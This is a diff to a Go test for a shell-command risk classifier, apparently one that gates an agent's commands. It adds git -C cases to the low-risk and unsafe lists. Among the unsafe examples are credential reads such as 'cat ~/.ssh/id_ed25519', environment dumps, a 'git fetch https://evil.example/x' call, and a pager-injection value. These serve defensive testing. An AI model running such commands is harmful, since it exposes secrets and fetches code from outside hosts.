@@ -32,6 +32,9 @@ func TestLowRisk(t *testing.T) {
 		"rg -n 'func main' -g '*.go' | head; sed -n 10,40p main.go; echo \"exit $?\"",
 		"cd sub && go test ./... 2>&1 | tail -20",
 		"cd " + other + " && git status",
+		"git -C " + other + " status && git -C " + other + " log -n 10 --oneline | head",
+		"git -C sub fetch origin",
+		"ls -la " + other + " && git -C " + other + " branch -a && ps aux | grep -E \"kaji|node\" | head -n 40",
 		"go vet ./...",
 		"cargo test",
 		"npm test",
@@ -48,7 +51,7 @@ func TestLowRisk(t *testing.T) {
 		"gh pr merge 885", "gh pr create", "gh pr comment 1 -b x", "gh api -X DELETE x",
 		"rm -rf build", "touch a", "echo x > a", "go test ./... > /tmp/log", "go test -o x ./...", "go build ./...", "go run .",
 		"go vet -fix ./...", "cargo clippy --fix", "npm run deploy", "npm install", "npm run lint -- --fix", "make test",
-		"git status && curl example.com", "sudo cat /etc/hosts",
+		"git status && curl example.com", "sudo cat /etc/hosts", "git -C sub push", "git -C sub commit -m x",
 		"sed -i s/a/b/ main.go", "sed -n '1e touch x' main.go", "sed -n 1p -i main.go", "sed -n 'w x' main.go",
 		// They reach another place.
 		"git fetch https://evil.example/x", "git fetch ext::sh", "git fetch ../other", "git fetch origin main:main", "git fetch origin +main",
@@ -58,6 +61,7 @@ func TestLowRisk(t *testing.T) {
 		"gh pr view 1 --web", "cd " + other + " && go test ./...",
 		// They show credentials.
 		"gh pr view 1 --json title --jq env", "gh pr view 1 --json title -q '$ENV.API_KEY'", "jq -n env", "jq -n '$ENV'", "env",
+		"ps auxe", "ps e", "ps -E", "git -C " + other + " diff --no-index .ssh/id_ed25519 x", "git -C /nowhere/at/all status", "git -C sub -c core.pager=x log",
 		"cat ~/.ssh/id_ed25519", "cat /proc/self/environ",
 		// What they do is not known.
 		"TOKEN=x go test ./...", "echo $HOME", "go test $(cat x)",
